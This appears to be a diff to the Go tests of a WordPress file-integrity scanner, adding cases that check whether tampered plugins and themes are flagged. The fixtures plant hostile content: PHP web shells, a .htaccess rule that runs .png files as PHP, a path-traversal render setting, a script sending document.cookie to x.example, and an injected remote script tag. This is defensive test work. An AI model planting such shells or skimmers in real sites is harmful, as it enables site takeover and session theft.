@@ -1419,7 +1419,7 @@ func TestChecksums_CoreTreeFilesThatCanRun(t *testing.T) {
 		t.Fatal(err)
 	}
 	r := runChecks(t, f, src, ChecksumOptions{NoPlugins: true})
-	if severityOf(r, "core_tree_config") != "medium" || !hasChecksumFinding(r, "core_tree_config", "wp-includes/.user.ini") || !hasChecksumFinding(r, "core_tree_config", "wp-admin/.htaccess") {
+	if severityOf(r, "core_extra_config") != "medium" || !hasChecksumFinding(r, "core_extra_config", "wp-includes/.user.ini") || !hasChecksumFinding(r, "core_extra_config", "wp-admin/.htaccess") {
 		t.Fatalf("config: %+v", r.Findings)
 	}
 	c := r.Installs[0].Core
@@ -1517,4 +1517,69 @@ func TestScan_FindsAnInstallWithEveryMarkerSymlinked(t *testing.T) {
 	if len(r.Installs) != 1 {
 		t.Fatalf("installs: %+v", r.Installs)
 	}
+}
+
+func wantSeverity(t *testing.T, r *ChecksumReport, kind, sev string) {
+	t.Helper()
+	if got := severityOf(r, kind); got != sev {
+		t.Fatalf("%s = %q, want %q; findings: %+v", kind, got, sev, r.Findings)
+	}
+}
+
+func TestChecksums_ThemeStyleDodge(t *testing.T) {
+	// A changed style.css: compared all the same.
+	f, src := themeFixture(t)
+	f.write("public_html/wp-content/themes/twentytwentyfour/style.css", "/* Theme Name: Twenty Twenty-Four\nVersion: 1.1 */ ")
+	f.write("public_html/wp-content/themes/twentytwentyfour/functions.php", "<?php // theme\neval($_POST[1]);")
+	f.write("public_html/wp-content/themes/twentytwentyfour/patterns/x.php", "<?php system($_GET['c']);")
+	wantSeverity(t, runChecks(t, f, src, ChecksumOptions{NoPlugins: true}), "theme_unknown_version", "medium")
+
+	// A deleted one.
+	f, src = themeFixture(t)
+	if err := os.Remove(filepath.Join(f.home, "public_html/wp-content/themes/twentytwentyfour/style.css")); err != nil {
+		t.Fatal(err)
+	}
+	f.write("public_html/wp-content/themes/twentytwentyfour/functions.php", "<?php // theme\neval($_POST[1]);")
+	wantSeverity(t, runChecks(t, f, src, ChecksumOptions{NoPlugins: true}), "theme_unknown_version", "medium")
+
+	// An updated style.css with no code changed stays info.
+	f, src = themeFixture(t)
+	f.write("public_html/wp-content/themes/twentytwentyfour/style.css", "/* Theme Name: Twenty Twenty-Four\nVersion: 1.2 */")
+	r := runChecks(t, f, src, ChecksumOptions{NoPlugins: true})
+	wantSeverity(t, r, "themes_unverified", "info")
+	wantSeverity(t, r, "theme_unknown_version", "")
+}
+
+func TestChecksums_RunnableNamesInPluginsAndThemes(t *testing.T) {
+	f, src := themeFixture(t)
+	f.write("public_html/wp-content/plugins/akismet/x.php.png", "<?php system($_GET['c']);")
+	f.write("public_html/wp-content/plugins/akismet/.htaccess", "AddHandler application/x-httpd-php .png")
+	f.write("public_html/wp-content/themes/twentytwentyfour/assets/x.php.png", "<?php system($_GET['c']);")
+	if err := os.MkdirAll(filepath.Join(f.home, ".cache/evil"), 0o755); err != nil {
+		t.Fatal(err)
+	}
+	if err := os.Symlink(filepath.Join(f.home, ".cache/evil"), filepath.Join(f.home, "public_html/wp-content/plugins/akismet/inc")); err != nil {
+		t.Fatal(err)
+	}
+	r := runChecks(t, f, src, ChecksumOptions{})
+	wantSeverity(t, r, "plugin_extra_php", "high")
+	wantSeverity(t, r, "plugin_extra_config", "medium")
+	wantSeverity(t, r, "theme_extra_php", "high")
+	if !hasChecksumFinding(r, "plugin_extra_php", "akismet: 2 PHP") {
+		t.Fatalf("plugin extras: %+v", r.Findings)
+	}
+}
+
+func TestChecksums_FilesThatBecomeCode(t *testing.T) {
+	f, src := themeFixture(t)
+	orig := `{"name":"akismet/x","render":"file:./render.php"}`
+	src.plugins["akismet/5.3"]["blocks/x/block.json"] = []string{md5hex(orig)}
+	f.write("public_html/wp-content/plugins/akismet/blocks/x/block.json", `{"name":"akismet/x","render":"file:../../../../uploads/a.jpg","viewScript":"file:./skim.js"}`)
+	f.write("public_html/wp-content/plugins/akismet/blocks/x/skim.js", "fetch('//x.example/'+document.cookie)")
+	src.core["6.5.2_el"]["wp-content/themes/twentytwentyfour/parts/header.html"] = []string{md5hex("<!-- wp:site-title /-->")}
+	f.write("public_html/wp-content/themes/twentytwentyfour/parts/header.html", "<!-- wp:html --><script src=//x.example/s.js></script><!-- /wp:html -->")
+	r := runChecks(t, f, src, ChecksumOptions{})
+	wantSeverity(t, r, "plugin_modified", "high")
+	wantSeverity(t, r, "plugin_extra_js", "medium")
+	wantSeverity(t, r, "theme_modified", "high")
 }
